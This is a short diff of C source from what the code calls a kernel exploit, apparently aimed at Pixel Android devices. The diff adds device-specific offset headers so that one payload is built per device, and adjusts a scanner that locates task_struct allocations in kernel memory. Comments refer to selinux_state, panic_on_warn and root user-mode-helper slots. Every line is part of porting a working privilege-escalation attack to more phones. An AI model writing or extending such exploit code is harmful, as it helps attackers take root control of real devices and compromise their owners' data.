@@ -42,8 +42,13 @@
 #define SOCKBUF 8192
 
 /* All kernel-build-specific constants (sites, cache sizes, struct offsets,
- * link-time symbols) live in offsets.h; only exploit tuning stays here. */
+ * link-time symbols) live in the profile headers; only exploit tuning stays
+ * here. Each device build compiles one payload with its own header. */
+#ifdef PIXEL_PROFILE_TEGU
+#include "offsets_tegu.h"
+#else
 #include "offsets.h"
+#endif
 
 /* (selinux_state / panic_on_warn / workqueue-UMH constants: offsets.h) */
 /* (umh struct layouts + ROOT_UMH_* page slots: offsets.h) */
@@ -400,8 +405,8 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
         alloc = u64(b, i + 24);
         if (!is_kernel_ptr(ptr))
             continue;
-        /* task_struct_cachep object_size is sizeof(struct task_struct),
-         * 0x12c0; it is 64-byte aligned so bytes_alloc is the same. */
+        /* task_struct_cachep object_size is the profile's TASK_ALLOC_BYTES
+         * (bytes_req; bytes_alloc is only the same when already aligned). */
         if (req != TASK_ALLOC_BYTES && alloc != TASK_ALLOC_BYTES)
             continue;
         *out = ptr;
